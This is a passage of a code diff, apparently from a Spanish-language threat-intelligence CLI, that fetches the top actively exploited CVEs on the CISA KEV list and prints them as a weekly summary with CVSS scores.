+        const d     = await ctiGet('/cves', { per_page: 10, sort_by: 'risk_score', kev_only: 'true' });
+        const items = d.items || [];
+        pl(`\n${C.bold}📅 Top Amenazas — Esta Semana${C.reset}`);
+        pl(`  Nuevos 7d: ${C.yellow}${stats.new_7d||0}${C.reset}  Críticos: ${C.red}${stats.critical||0}${C.reset}  Explotados: ${C.red}${stats.actively_exploited||0}${C.reset}  KEV: ${C.red}${stats.in_cisa_kev||0}${C.reset}`);
+        pl(`\n${C.bold}Top CVEs activos (CISA KEV):${C.reset}`);
+        items.forEach((c,i) => pl(`  ${i+1}. ${C.red}${c.cve_id}${C.reset} CVSS:${C.bold}${c.cvss_v3_score||'?'}${C.reset} — ${(c.description||'').slice(0,80)}...`));
+      } catch(e) { pl(`${C.red}Error CTI: ${e.message}${C.reset}`); }
       break;
     }
 
